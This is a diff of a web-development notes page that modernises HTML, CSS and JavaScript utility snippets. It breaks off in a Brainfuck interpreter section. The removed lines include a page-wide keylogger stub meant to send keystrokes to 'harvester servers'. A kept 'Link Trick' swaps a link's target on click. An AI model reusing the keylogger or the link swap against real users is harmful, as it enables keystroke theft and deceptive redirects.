@@ -1,7 +1,7 @@
 ---
 date: 2023-12-22
 modified: 2025-01-27
-description: Libraries
+description: HTML and CSS references, JavaScript helpers, browser APIs, and static-page encryption
 tags:
 - Tech
 - Scripting
@@ -9,39 +9,31 @@ tags:
 
 # Basics
 
-Libraries
+Web references and small, reusable examples for HTML, CSS, and JavaScript.
 
-- <https://htmx.org/>
-- <https://htmlboilerplates.com/>
+- HTML interactions: <https://htmx.org/>
+- HTML starter templates: <https://htmlboilerplates.com/>
 
 ## Standards
 
-Status Codes
+HTTP status codes
 
-- <https://statuses.now.sh/>
-- <https://httpstatuses.com/>
+- <https://statuses.vercel.app/>
+- <https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Status>
 - <https://http.cat/>
 
-Example Text and Pictures
+Example text and pictures
 
 - <https://picsum.photos/>
 - <https://www.loremipsum.de/>
 - <https://lipsum.com/>
 
-Other:
+Other references
 
-- Browser Standards: <https://browseraudit.com>
-- SSL Settings <https://ssl-config.mozilla.org/>
-- Security.txt <https://securitytxt.org/>
-- Web Manifest <https://www.pwabuilder.com/generate>
-
-## Encypt Static Page
-
-How to encypt a static page with [staticrypt](https://github.com/robinmoisson/staticrypt)
-
-``` sh
-npx staticrypt index.html password
-```
+- Browser standards: <https://browseraudit.com>
+- TLS configuration: <https://ssl-config.mozilla.org/>
+- Security.txt: <https://securitytxt.org/>
+- Web app manifests: <https://www.pwabuilder.com/generate>
 
 ## HTML
 
@@ -69,29 +61,37 @@ npx staticrypt index.html password
           (((((((((((((((
 ```
 
-### Show Base64 Images
+### Show Base64 images
+
+Replace the placeholder with Base64-encoded image bytes and match the MIME type to the image format.
 
 ``` html
-<img src="data:image/png;base64,<Base64codehere>"/>
+<img src="data:image/png;base64,BASE64_IMAGE_BYTES" alt="Description of the image">
 ```
 
 ### Link Trick
 
+The click handler changes `href` before the browser follows the link.
+
 ``` html
 <!doctype html>
+<html lang="en">
 <head>
-<script>
-  function tricked() {
-    document.getElementById("naughty").href="http://www.bad.org";
-  }
-</script>
+  <meta charset="utf-8">
+  <title>Link Trick</title>
+  <script>
+    function tricked() {
+      document.getElementById("naughty").href = "https://example.org/";
+    }
+  </script>
 </head>
 <body>
-  <a href="http://www.google.com" onclick="tricked()" id="naughty">www.google.com</a>
+  <a href="https://example.com/" onclick="tricked()" id="naughty">example.com</a>
 </body>
+</html>
 ```
 
-### Empty HTML File Template
+### Empty HTML file template
 
 ``` html
 <!doctype html>
@@ -99,7 +99,6 @@ npx staticrypt index.html password
 <head>
     <meta charset="utf-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta http-equiv="x-ua-compatible" content="ie=edge">
     <meta name="description" content="">
     <title>Minimal base.html</title>
 </head>
@@ -111,18 +110,30 @@ npx staticrypt index.html password
 
 ### Data list
 
-``` HTML
+`datalist` suggests values; it does not restrict the input to those options.
+
+``` html
 <label for="input">Search for a word:</label>
-<input list="datalist" id="input" name="example" />
+<input list="datalist" id="input" name="example">
 <datalist id="datalist">
-  <option value="type">
-  <option value="random">
-  <option value="words">
-  <option value="in">
-  <option value="the">
-  <option value="input">
+  <option value="type"></option>
+  <option value="random"></option>
+  <option value="words"></option>
+  <option value="in"></option>
+  <option value="the"></option>
+  <option value="input"></option>
 </datalist>
 ```
+
+### Encrypt a static page
+
+[StatiCrypt](https://github.com/robinmoisson/staticrypt) encrypts HTML and produces a password-prompt page that decrypts it in the browser.
+
+``` sh
+npx staticrypt index.html
+```
+
+This prompts for a password and writes `encrypted/index.html`. To specify the password explicitly, use `npx staticrypt index.html -p "YOUR_PASSWORD"`; it is not a second positional argument. StatiCrypt v3 uses WebCrypto, so serve the generated page over HTTPS or localhost.
 
 ### Example 404s
 
@@ -187,18 +198,18 @@ We asked some leading economists.
 
 ### Links
 
-Lern CSS
+Learn CSS
 
 - <https://web.dev/learn/css/>
 
-CSS Tools
+CSS tools
 
 - <http://www.patternify.com/>
 - <http://css3generator.com/>
 - <https://3dbook.xyz/>
 - <https://spritegen.website-performance.org/>
 
-CSS Templates
+CSS templates
 
 - NES <https://nostalgic-css.github.io/NES.css/>
 - Windows 98 <https://jdan.github.io/98.css/>
@@ -211,17 +222,17 @@ CSS Templates
 - Amiga Workbench <https://github.com/renkman/Renkbench>
 - AnderShell 3000 <https://github.com/andersevenrud/retro-css-shell-demo>
 - Paper <https://www.getpapercss.com/>
-- LaTeX <https://latex.now.sh/>
+- LaTeX <https://latex.vercel.app/>
 - Commodore 64 <http://pixelambacht.nl/2013/css3-c64/>
-- Old Internet <https://code.divshot.com/geo-bootstrap/>
+- Old Internet / Geo for Bootstrap (historical theme) <https://github.com/divshot/geo-bootstrap>
 
 Lists of others
 
 - sw-yx spark-joy <https://github.com/sw-yx/spark-joy>
 
-### CSS Examples
+### CSS reset
 
-CSS reset template ([source](https://www.joshwcomeau.com/css/custom-css-reset/)). What it does:
+A CSS reset template ([source](https://www.joshwcomeau.com/css/custom-css-reset/)). What it does:
 
 - Use a more-intuitive box-sizing model
 - Remove default margin
@@ -233,9 +244,7 @@ CSS reset template ([source](https://www.joshwcomeau.com/css/custom-css-reset/))
 - Avoid text overflows
 - Create a root stacking context
 
-Code:
-
-```css
+``` css
 *, *::before, *::after {
   box-sizing: border-box;
 }
@@ -271,17 +280,17 @@ p, h1, h2, h3, h4, h5, h6 {
 }
 ```
 
-ASCII Boarder
+### ASCII border
 
 ``` html
-<div class="broider"><br/></div>
+<div class="broider"><br></div>
 ```
 
 ``` css
 .broider {
-    border-image:  url("data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAFQAAABUCAYAAAAcaxDBAAAC4UlEQVR4Xu2cQXLjMAwE4/fllofm5vcllaOoqnS1B5KtZPa2S5AEmgOQouS9vS1/3j/ev9Z/m/z7/fN+S8Yj/9LxLY91vl1w5HAC46dvGjD5l45foAuBApWSf3mFrg4evcJ2fOuftacUJ3/X+W6pAySwdHzb39oXKJwSChQkbgFZ+8srlEoEtduaRvYF2pSfffIixTXlKcflwf3pQKmGyHi1+bTi6OBvHbT+nf4svwZkHbb2FmDqX4ECcbuABXo0UEoRW/SpplkFkH/Ubuez9vqyt0C3S7a7HKEVpVOAXcG06Ft/0/lsfFXoQjzNwMsBJcVMZxTNd/mUpwAL9MUvO2gBq9DhBRwHanfddcXTcyrNT+NTf9seb0p2wgKFY0WBbglUoVYRYD9+OUK74rD/eri0plJ8BSqXpEAP3gPW9ahCpxVqLwPSRzvpf2x+dnzxt02pwzExGCD1z/Yv0OEFKdACdUXCpmy6R1ShVWgV6ggMW5+e8lQz0vjoUS0d3/ZPn+XX+U7/nVKBDv+SrkALVFURTHmqqVZx6aagonvAOPVPv6SbntAuyAOMVJfp+PAVyPSEBbrUVAskXRAltweMU/+a8nCDnwqmKT+cgQVaoA8Uyl+6PL2G2nBsTbLjp/bps318sLcBFCjsggW6JVCFHiyY3SsQq0Brn5YAqnn2c0ny3/pboEC0QJdPvknRVSjc175cypPE7UHY2qf3saTI6fhWf/V7eQvI2hfo8M9UCrRANxo4PeVpV6V2WwPpPXqaEU+voQSM2gv05NfS/26XJwVS+59XKAGgdgvI2tP8afvutsmeEymlrIMWkLW3/lj7ArXE5OVJfGxK/bOKs/apf9R/XKEUYHrOO7vEEECKJ1ZogW7/O88CtZJc7Hef4qS7fBV6cYUevYBWsJdXaIFCzSFAtiTRLkzzVaFAIF0QAozfh9K57+gVtveXNmCyt+345UiBOqQF6nihdYEiImewAv0GkuAMuOoLGeUAAAAASUVORK5CYII=") 28 /  28px / 0 round;
-    border-width:  28px;
-    border-style:  solid;
+    border-image: url("data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAFQAAABUCAYAAAAcaxDBAAAC4UlEQVR4Xu2cQXLjMAwE4/fllofm5vcllaOoqnS1B5KtZPa2S5AEmgOQouS9vS1/3j/ev9Z/m/z7/fN+S8Yj/9LxLY91vl1w5HAC46dvGjD5l45foAuBApWSf3mFrg4evcJ2fOuftacUJ3/X+W6pAySwdHzb39oXKJwSChQkbgFZ+8srlEoEtduaRvYF2pSfffIixTXlKcflwf3pQKmGyHi1+bTi6OBvHbT+nf4svwZkHbb2FmDqX4ECcbuABXo0UEoRW/SpplkFkH/Ubuez9vqyt0C3S7a7HKEVpVOAXcG06Ft/0/lsfFXoQjzNwMsBJcVMZxTNd/mUpwAL9MUvO2gBq9DhBRwHanfddcXTcyrNT+NTf9seb0p2wgKFY0WBbglUoVYRYD9+OUK74rD/eri0plJ8BSqXpEAP3gPW9ahCpxVqLwPSRzvpf2x+dnzxt02pwzExGCD1z/Yv0OEFKdACdUXCpmy6R1ShVWgV6ggMW5+e8lQz0vjoUS0d3/ZPn+XX+U7/nVKBDv+SrkALVFURTHmqqVZx6aagonvAOPVPv6SbntAuyAOMVJfp+PAVyPSEBbrUVAskXRAltweMU/+a8nCDnwqmKT+cgQVaoA8Uyl+6PL2G2nBsTbLjp/bps318sLcBFCjsggW6JVCFHiyY3SsQq0Brn5YAqnn2c0ny3/pboEC0QJdPvknRVSjc175cypPE7UHY2qf3saTI6fhWf/V7eQvI2hfo8M9UCrRANxo4PeVpV6V2WwPpPXqaEU+voQSM2gv05NfS/26XJwVS+59XKAGgdgvI2tP8afvutsmeEymlrIMWkLW3/lj7ArXE5OVJfGxK/bOKs/apf9R/XKEUYHrOO7vEEECKJ1ZogW7/O88CtZJc7Hef4qS7fBV6cYUevYBWsJdXaIFCzSFAtiTRLkzzVaFAIF0QAozfh9K57+gVtveXNmCyt+345UiBOqQF6nihdYEiImewAv0GkuAMuOoLGeUAAAAASUVORK5CYII=") 28 / 28px / 0 round;
+    border-width: 28px;
+    border-style: solid;
 }
 ```
 
@@ -289,261 +298,283 @@ ASCII Boarder
 
 ![javascript](_javascript.webp)
 
-## Cool JS libraries
+### Libraries
 
-- d3.js: <https://threejs.org/>
-- three.js: <https://d3js.org/>
+- d3.js (data visualization): <https://d3js.org/>
+- three.js (3D graphics): <https://threejs.org/>
 
-### Keylogger
-
-``` js
-(() => {
-  let buffer = []
-  let limit  = 1024
-  let start  = Date.now()
-
-  let timeout = null
-  let delay   = 1500
-
-  let feast = (payload) => {
-    // Replace this with a POST to your harvester servers.
-    console.log(payload)
-  }
-
-  let harvest = () => {
-    let end     = Date.now()
-    let payload = {c: buffer, s: start, e: end}
-
-    feast(payload)
-
-    buffer = []
-    start  = Date.now()
-  }
-
-  document.addEventListener('keydown', (event) => {
-    let key   = event.key || event.keyCode;
-    let entry = {k: key, t: Date.now()}
-
-    buffer.push(entry)
-    if (buffer.length >= limit) { harvest() }
-
-    clearTimeout(timeout)
-    timeout = setTimeout(() => { harvest() }, delay);
-  })
-})()
-```
-
-### Viewport
-
-Set viewport based on mobile or desktop
-
-``` js
-var viewMode = getCookie("view-mode");
-if(viewMode == "desktop"){
-    viewport.setAttribute('content', 'width=1024');
-}else if (viewMode == "mobile"){
-    viewport.setAttribute('content', 'width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no');
-}
-```
-
-### Integer Stuff
+### Integers
 
 #### Greatest common divisor (GCD)
 
-Base case is when `y` equals `0`. In this case, return `x`.
-Otherwise, return the GCD of `y` and the remainder of the division `x/y`.
+The Euclidean algorithm repeatedly replaces the pair with the divisor and remainder. Take absolute values so the result is nonnegative; `gcd(0, 0)` returns `0`.
 
-```js
-var gcd = (x , y) => !y ? x : gcd(y, x % y);
+``` js
+function gcd(x, y) {
+  if (!Number.isSafeInteger(x) || !Number.isSafeInteger(y)) {
+    throw new TypeError("GCD requires safe integers");
+  }
+  x = Math.abs(x);
+  y = Math.abs(y);
+  while (y !== 0) {
+    [x, y] = [y, x % y];
+  }
+  return x;
+}
 ```
 
 #### Even or odd number
 
-Use `Math.abs()` to extend logic to negative numbers, check using the modulo (`%`) operator.
-Return `true` if the number is even, `false` if the number is odd.
+Return `true` for an even integer, including negative integers, and `false` otherwise.
 
-```js
-var isEven = num => Math.abs(num) % 2 === 0;
+``` js
+const isEven = num => Number.isInteger(num) && num % 2 === 0;
+```
+
+#### Factorial
+
+Multiply the integers from `2` to `n`; `0!` is `1`. This Number-based version accepts `0` through `170`. Results above `18!` can lose integer precision; use BigInt when exact larger results are needed.
+
+``` js
+function factorial(n) {
+  if (!Number.isInteger(n) || n < 0 || n > 170) {
+    throw new RangeError("Factorial requires an integer from 0 to 170");
+  }
+  let result = 1;
+  for (let i = 2; i <= n; i++) {
+    result *= i;
+  }
+  return result;
+}
+```
+
+#### Prefix an integer with zeros
+
+`length` is the minimum number of digits, not a truncation limit. Keep a negative sign outside the padded digits.
+
+``` js
+function PrefixInteger(num, length) {
+  if (!Number.isSafeInteger(num) || !Number.isSafeInteger(length) || length < 0) {
+    throw new RangeError("Expected a safe integer and a nonnegative digit width");
+  }
+  const digits = Math.abs(num).toString().padStart(length, "0");
+  return num < 0 ? "-" + digits : digits;
+}
+
+PrefixInteger(-12, 4); // "-0012"
+PrefixInteger(12345, 3); // "12345"
 ```
 
 ### String manipulation
 
-#### Sort characters in string (alphabetical)
+#### Sort characters in a string
 
-Split the string using `split('')`, `sort()` utilizing `localeCompare()`, recombine using `join('')`.
+Iterate over Unicode code points, sort using `localeCompare()`, and recombine with `join('')`. The order follows the runtime's locale.
 
-```js
-var sortCharactersInString = str =>
-  str.split('').sort( (a,b) => a.localeCompare(b) ).join('');
+``` js
+const sortCharactersInString = str =>
+  [...str].sort((a, b) => a.localeCompare(b)).join("");
 ```
 
-#### Capitalize first letter
+#### Capitalize the first letter
 
-Use `toUpperCase()` to capitalize first letter, `slice(1)` to get the rest of the string.
+Uppercase the first code point and retain the rest. An empty string stays empty.
 
-```js
-var capitalize = str => str[0].toUpperCase() + str.slice(1);
-```
-
-#### Anagrams of string (with duplicates)
-
-Use recursion.
-For each letter in the given string, create all the partial anagrams for the rest of its letters.
-Use `map()` to combine the letter with each partial anagram, then `reduce()` to combine all anagrams in one array.
-Base cases are for string `length` equal to `2` or `1`.
-
-```js
-var anagrams = s => {
-  if(s.length <= 2)  return s.length === 2 ? [s, s[1] + s[0]] : [s];
-  return s.split('').reduce( (a,l,i) => {
-    anagrams(s.slice(0,i) + s.slice(i+1)).map( v => a.push(l+v) );
-    return a;
-  }, []);
+``` js
+function capitalize(str) {
+  const [first = "", ...rest] = str;
+  return first.toUpperCase() + rest.join("");
 }
 ```
 
-#### Escape regular expression
+#### Anagrams of a string (with duplicates)
 
-Use `replace()` to escape special characters.
+Recursively place each character before all permutations of the remaining characters. Repeated letters produce duplicate results; the number of results grows as `n!`.
 
-```js
-var escapeRegExp = s =>
-  s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+``` js
+function anagrams(str) {
+  const letters = [...str];
+  if (letters.length === 0) return [""];
+  return letters.flatMap((letter, i) =>
+    anagrams(letters.slice(0, i).concat(letters.slice(i + 1)).join(""))
+      .map(rest => letter + rest)
+  );
+}
+```
+
+#### Escape a regular expression
+
+Escape regex metacharacters before inserting literal text into a pattern.
+
+``` js
+const escapeRegExp = str =>
+  str.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
+```
+
+#### String converter
+
+Use `escapeRegExp` from the previous example. Match literal keys, trying longer keys first so `bb` wins over `b`. Replacements are made in one pass.
+
+``` js
+function CreateTranslator(translationTable) {
+  const keys = Object.keys(translationTable).sort((a, b) => b.length - a.length);
+  if (keys.some(key => key.length === 0)) {
+    throw new RangeError("Translation keys must not be empty");
+  }
+  if (keys.length === 0) return str => str;
+  const pattern = new RegExp(keys.map(escapeRegExp).join("|"), "g");
+  return str => str.replace(pattern, match => String(translationTable[match]));
+}
+
+const translationTable = { a: 1, bb: 2, b: 3, c: 4 };
+const MyTranslator = CreateTranslator(translationTable);
+MyTranslator("aabbbc"); // "11234"
+```
+
+#### Escape and unescape HTML entities
+
+Escape `&`, `<`, `>`, and quotes for HTML text or quoted attribute values. Non-ASCII characters can remain UTF-8 text.
+
+The decoder uses the browser's entity parser rather than a hand-maintained table. It decodes named and numeric references once, leaving literal tags as text.
+
+``` js
+function escapeHtml(str) {
+  const entities = { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" };
+  return str.replace(/[&<>"']/g, char => entities[char]);
+}
+
+function unescapeHtml(str) {
+  const textarea = document.createElement("textarea");
+  textarea.innerHTML = str.replace(/</g, "&lt;");
+  return textarea.value;
 }
 ```
 
 ### Arrays
 
-#### Filter out non-unique values in an array
+#### Filter out non-unique values
 
-Use `Array.filter()` for an array containing only the unique values.
+Keep only values that occur exactly once. Map keys use the same equality rules as Set keys: `NaN` matches `NaN`, and objects are compared by reference.
 
-```js
-const unique = arr => arr.filter(i => arr.indexOf(i) === arr.lastIndexOf(i));
-// unique([1,2,2,3,4,4,5]) → [1,3,5]
+``` js
+function nonRepeating(arr) {
+  const counts = new Map();
+  for (const value of arr) {
+    counts.set(value, (counts.get(value) || 0) + 1);
+  }
+  return arr.filter(value => counts.get(value) === 1);
+}
+// nonRepeating([1, 2, 2, 3, 4, 4, 5]) => [1, 3, 5]
 ```
 
-#### Flatten array
+#### Flatten an array
 
-Use `reduce()` to get all elements that are not arrays, flatten each element that is an array.
+Recursively flatten nested arrays.
 
-```js
-var flatten = arr =>
-  arr.reduce( (a, v) => a.concat( Array.isArray(v) ? flatten(v) : v ), []);
+``` js
+const flatten = arr =>
+  arr.reduce((acc, value) => acc.concat(Array.isArray(value) ? flatten(value) : value), []);
 ```
 
-#### Average of array of numbers
+#### Average of an array of numbers
 
-Use `reduce()` to add each value to an accumulator, initialized with a value of `0`, divide by the `length` of the array.
+Sum the values and divide by the number of elements. If the sum overflows, scale the values before adding instead. Reject empty arrays, missing elements, and non-finite numbers explicitly.
 
-```js
-var average = arr =>
-  arr.reduce( (acc , val) => acc + val, 0) / arr.length;
+``` js
+function average(arr) {
+  if (arr.length === 0) throw new RangeError("Cannot average an empty array");
+  for (const value of arr) {
+    if (!Number.isFinite(value)) throw new TypeError("Average requires finite numbers");
+  }
+  const total = arr.reduce((acc, value) => acc + value, 0);
+  return Number.isFinite(total)
+    ? total / arr.length
+    : arr.reduce((acc, value) => acc + value / arr.length, 0);
+}
 ```
 
-#### Count occurrences of a value in array
+#### Count occurrences of a value
 
-Use `filter()` to create an array containing only the items with the specified value, count them using `length`.
+Filter using strict equality and count the matches.
 
-```js
-var countOccurrences = (arr, value) => arr.filter(v => v === value).length;
+``` js
+const countOccurrences = (arr, value) => arr.filter(item => item === value).length;
 ```
 
 #### Difference between arrays
 
-Use `filter()` to remove values that are part of `values`, determined using `indexOf()`.
+Keep values from the first array that are absent from the second. Duplicates in the first array are preserved.
 
-```js
-var difference = (arr, values) =>
-  arr.filter(v => values.indexOf(v) === -1);
+``` js
+const difference = (arr, values) => arr.filter(value => !values.includes(value));
 ```
 
-#### Return last of list
+#### First, last, and all but the last
 
-Return `arr.slice(-1)[0]`.
+`first` and `last` return `undefined` for an empty array. `initial` returns an array without its final element, or `[]` for an empty array.
 
-```js
-var initial = arr => arr.slice(-1)[0];
+``` js
+const first = arr => arr[0];
+const last = arr => arr.at(-1);
+const initial = arr => arr.slice(0, -1);
 ```
 
-#### Return first of list
+#### Intersection between arrays
 
-Return `arr.slice(0,-1)`.
+Keep values from the first array that also occur in the second. Duplicates in the first array are preserved.
 
-```js
-var initial = arr => arr.slice(0,-1);
-```
-
-#### Similarity between arrays
-
-Use `filter()` to remove values that are not part of `values`, determined using `indexOf()`.
-
-```js
-var difference = (arr, values) =>
-  arr.filter(v => values.indexOf(v) !== -1);
+``` js
+const intersection = (arr, values) => arr.filter(value => values.includes(value));
 ```
 
 #### Powerset
 
-Use `reduce()` combined with `map()` to iterate over elements and combine into an array containing all combinations.
+Start with the empty subset. For each value, add a copy of every existing subset with that value included. There are `2^n` subsets for `n` input elements.
 
-```js
-var powerset = arr =>
-  arr.reduce( (a,v) => a.concat(a.map( r => [v].concat(r) )), [[]]);
+``` js
+const powerset = arr =>
+  arr.reduce((acc, value) => acc.concat(acc.map(subset => [value].concat(subset))), [[]]);
 ```
 
-#### Unique values of array
+#### Unique values of an array
 
-Use ES6 `Set` and the `...rest` operator to discard all duplicated values.
+Use Set and spread syntax to discard duplicates while preserving first-occurrence order.
 
-```js
+``` js
 const unique = arr => [...new Set(arr)];
-// unique([1,2,2,3,4,4,5]) → [1,2,3,4,5]
+// unique([1, 2, 2, 3, 4, 4, 5]) => [1, 2, 3, 4, 5]
 ```
 
-#### Sum of array of numbers
+#### Sum of an array of numbers
 
-Use `reduce()` to add each value to an accumulator, initialized with a value of `0`.
+Add each value to an accumulator initialized to `0`. An empty array sums to `0`.
 
-```js
-var sum = arr =>
-  arr.reduce( (acc , val) => acc + val, 0);
-```
-
-#### Factorial
-
-Create an array of length `n+1`, use `reduce()` to get the product of every value in the given range, utilizing the index of each element.
-
-```js
-var factorial = n =>
-  Array.apply(null, [1].concat(Array(n))).reduce( (a, _, i) => a * i || 1 , 1);
-```
-
-### Loops
-
-#### Recursion
-
-If the number of provided arguments (`args`) is sufficient, call the passed function `f`.
-Otherwise return a curried function `f` that expects the rest of the arguments.
-
-```js
-var curry = f =>
-  (...args) =>
-    args.length >= f.length ? f(...args) : (...otherArgs) => curry(f)(...args, ...otherArgs)
+``` js
+const sum = arr => arr.reduce((acc, value) => acc + value, 0);
 ```
 
 ### Functions
 
-#### Measure time taken by function
+#### Currying
 
-Use `performance.now()` to get start and end time for the function, `console.log()` the time taken.
-First argument is the function name, subsequent arguments are passed to the function.
+If enough arguments have been supplied, call the function; otherwise return a function accepting the remaining arguments. This uses `f.length`, so functions with rest parameters or defaults need separate arity handling.
 
-```js
-var timeTaken = (f,...args) => {
-  var t0 = performance.now(), r = f(...args);
-  console.log(performance.now() - t0);
-  return r;
+``` js
+const curry = f =>
+  (...args) =>
+    args.length >= f.length ? f(...args) : (...otherArgs) => curry(f)(...args, ...otherArgs);
+```
+
+#### Measure time taken by a function
+
+Use `performance.now()` around a synchronous call. Log elapsed milliseconds and return the function's result; this does not measure completion of an asynchronous function.
+
+``` js
+function timeTaken(f, ...args) {
+  const start = performance.now();
+  const result = f(...args);
+  console.log(performance.now() - start);
+  return result;
 }
 ```
 
@@ -551,725 +582,206 @@ var timeTaken = (f,...args) => {
 
 #### RGB to hexadecimal
 
-Convert each value to a hexadecimal string, using `toString(16)`, then `padStart(2,'0')` to get a 2-digit hexadecimal value.
-Combine values using `join('')`.
+Convert three integer channels (`0` through `255`) into a six-digit hexadecimal string without a leading `#`.
 
-```js
-var rgbToHex = (r, g, b) =>
-  [r,g,b].map( v => v.toString(16).padStart(2,'0')).join('');
+``` js
+function rgbToHex(r, g, b) {
+  const channels = [r, g, b];
+  if (channels.some(value => !Number.isInteger(value) || value < 0 || value > 255)) {
+    throw new RangeError("RGB channels must be integers from 0 to 255");
+  }
+  return channels.map(value => value.toString(16).padStart(2, "0")).join("");
+}
 ```
 
 ### Randomize
 
-#### Randomize order of array
+#### Randomize the order of an array
 
-Use `sort()` to reorder elements, utilizing `Math.random()` to randomize the sorting.
+Use Fisher-Yates rather than a random sort comparator. This mutates the input array; pass `[...arr]` to shuffle a copy.
 
-```js
-var randomizeOrder = arr => arr.sort( (a,b) => Math.random() >= 0.5 ? -1 : 1)
+``` js
+function randomizeOrder(arr) {
+  for (let i = arr.length - 1; i > 0; i--) {
+    const j = Math.floor(Math.random() * (i + 1));
+    [arr[i], arr[j]] = [arr[j], arr[i]];
+  }
+  return arr;
+}
 ```
 
-#### Random number in range
+#### Random number in a range
 
-Use `Math.random()` to generate a random value, map it to the desired range using multiplication.
+Interpolate between finite bounds, with `min <= max`. Floating-point rounding can reach the upper bound; equal bounds return that value.
 
-```js
-var randomInRange = (min, max) => Math.random() * (max - min) + min;
+``` js
+function randomInRange(min, max) {
+  if (!Number.isFinite(min) || !Number.isFinite(max) || min > max) {
+    throw new RangeError("Expected finite bounds with min <= max");
+  }
+  const fraction = Math.random();
+  return min * (1 - fraction) + max * fraction;
+}
 ```
 
 #### UUID generator
 
-Use `crypto` API to generate a UUID, compliant with [RFC4122](https://www.ietf.org/rfc/rfc4122.txt) version 4.
+Generate a version 4 UUID using the Crypto API. In browsers, `crypto.randomUUID()` requires HTTPS or localhost. [RFC 9562](https://www.rfc-editor.org/rfc/rfc9562.html) replaces the older [RFC 4122](https://www.ietf.org/rfc/rfc4122.txt).
 
-```js
-var uuid = _ =>
-  ( [1e7]+-1e3+-4e3+-8e3+-1e11 ).replace( /[018]/g, c =>
-    (c ^ crypto.getRandomValues(new Uint8Array(1))[0] & 15 >> c / 4).toString(16)
-  )
+``` js
+const uuid = () => crypto.randomUUID();
 ```
 
-### Manipulate Web Page
+### Browser APIs
+
+#### Keyboard event logger
+
+Log keys from this textarea to the local console in batches of up to 1,024 events, or after 1.5 seconds without a key event. Run the script after the textarea exists.
+
+``` html
+<label for="key-log-input">Type to inspect keyboard events:</label>
+<textarea id="key-log-input"></textarea>
+```
+
+``` js
+(() => {
+  const input = document.getElementById("key-log-input");
+  if (!input) throw new Error("Missing key-log-input textarea");
+  const buffer = [];
+  const limit = 1024;
+  const delay = 1500;
+  let start = Date.now();
+  let timeout = null;
+
+  function harvest() {
+    clearTimeout(timeout);
+    if (buffer.length === 0) return;
+    const end = Date.now();
+    console.log({ c: buffer.splice(0), s: start, e: end });
+    start = end;
+  }
+
+  input.addEventListener("keydown", event => {
+    buffer.push({ k: event.key, t: Date.now() });
+    clearTimeout(timeout);
+    if (buffer.length >= limit) {
+      harvest();
+    } else {
+      timeout = setTimeout(harvest, delay);
+    }
+  });
+})();
+```
+
+#### Viewport
+
+Read the `view-mode` cookie and update an existing viewport meta element. `desktop` selects a fixed layout width; missing or other values select the device width. Browser zoom remains enabled.
+
+``` html
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+```
+
+``` js
+function setViewModeFromCookie() {
+  const viewport = document.querySelector('meta[name="viewport"]');
+  if (!viewport) throw new Error("Missing viewport meta element");
+  const cookie = document.cookie.split(";")
+    .map(part => part.trim())
+    .find(part => part.startsWith("view-mode="));
+  const mode = cookie ? decodeURIComponent(cookie.slice("view-mode=".length)) : "mobile";
+  viewport.setAttribute("content", mode === "desktop"
+    ? "width=1024, initial-scale=1.0"
+    : "width=device-width, initial-scale=1.0");
+}
+
+setViewModeFromCookie();
+```
 
 #### URL parameters
 
-Use `match()` with an appropriate regular expression to get all key-value pairs, `map()` them appropriately.
-Combine all key-value pairs into a single object using `Object.assign()` and the spread operator (`...`).
-Pass `location.search` as the argument to apply to the current `url`.
+Pass `location.search` or a query string, not a full URL. URLSearchParams decodes percent escapes and `+` spaces; Object.fromEntries returns an object with the last value for each repeated key. Empty queries produce `{}`, and keys without `=` have an empty string value. Use `URLSearchParams.getAll()` when every repeated value is needed.
 
-```js
-var getUrlParameters = url =>
-  Object.assign(...url.match(/([^?=&]+)(=([^&]*))?/g).map(m => {[f,v] = m.split('='); return {[f]:v}}));
+``` js
+const getUrlParameters = query => Object.fromEntries(new URLSearchParams(query));
+// getUrlParameters("?q=hello+world&tag=a&tag=b&empty")
+// => { q: "hello world", tag: "b", empty: "" }
 ```
 
-### Scroll to top
+#### Scroll to top
 
-Get distance from top using `document.documentElement.scrollTop` or `document.body.scrollTop`.
-Scroll by a fraction of the distance from top. Use `window.requestFrame()` to animate the scrolling.
+Use the browser's native scrolling animation instead of maintaining a requestAnimationFrame loop.
 
-```js
-var scrollToTop = _ => {
-  var c = document.documentElement.scrollTop || document.body.scrollTop;
-  if(c > 0) {
-    window.requestAnimationFrame(scrollToTop);
-    window.scrollTo(0, c - c/8);
-  }
-}
+``` js
+const scrollToTop = () => window.scrollTo({ top: 0, behavior: "smooth" });
 ```
 
-## Random unsorted
+#### Add a page to favorites
 
-prefix an integer with zeros
+Use **Ctrl+D** on Windows/Linux or **Cmd+D** on macOS. Modern browsers do not expose a cross-browser JavaScript API for adding bookmarks. The old `window.external.AddFavorite()` example was Internet Explorer-specific.
 
-```js
-function PrefixInteger(num, length) {
+#### 534 ways to reload the page with JavaScript
 
-return (Array(length).join('0') + num).slice(-length);
-}
+534 ways sounded impressive; you usually need one.
+
+``` js
+location.reload();
 ```
 
-String converter
+The old list mostly repeated dot/bracket notation and `window`/`self` aliases. `window.location.reload()` is the same call. The useful distinction is between reloading and navigation:
 
-```js
-function CreateTranslator(translationTable) function(s) s.replace(new RegExp([k for (k in translationTable)].join('|'), 'g'), function(str) translationTable[str]);
+- `location.reload()` reloads the current URL.
+- `location.assign(location.href)` navigates to the current URL; navigation can create a history entry.
+- `location.replace(location.href)` navigates while replacing the current history entry.
 
-var translationTable = { a:1, bb:2, b:3, c:4 };
-var MyTranslater = CreateTranslator( translationTable );
-MyTranslater('aabbbc'); // returns: 11234
-```
+Navigation to the same URL with a fragment can be a same-document operation rather than a reload. `reload(true)` is a Firefox-only cache-bypass extension, not a portable hard-refresh command.
 
 ### Brainfuck interpreter
 
-```js
-var code = '++++++++++[>+++++++>++++++++++>+++>+<<<<-]>++.>+.+++++++..+++.>++.&lt;&lt;+++++++++++++++.>.+++.------.--------.>+.>.';
-var inp = '23\\n';
-var out = '';
+This interpreter uses wrapping 8-bit cells and a tape that extends in both directions. End-of-input writes `0`; non-instruction characters are ignored. Unmatched brackets throw SyntaxError, and exceeding `maxSteps` throws rather than silently returning partial output.
 
-var codeSize = code.length;
-var i = 0, ip = 0, cp = 0, dp = 0, m = {};
-
-var loopIn = {}, loopOut = {};
-var tmp = \[];
-for ( var cp = 0; cp &lt; codeSize ; cp++ )
-if ( code[cp] == '\[' )
-        tmp.push(cp);
-else
-if ( code[cp] == ']' )
-            loopOut\[loopIn[cp] = tmp.pop()] = cp;
-
-for (var cp = 0; cp &lt; codeSize && i &lt; 100000; cp++, i++) {
-
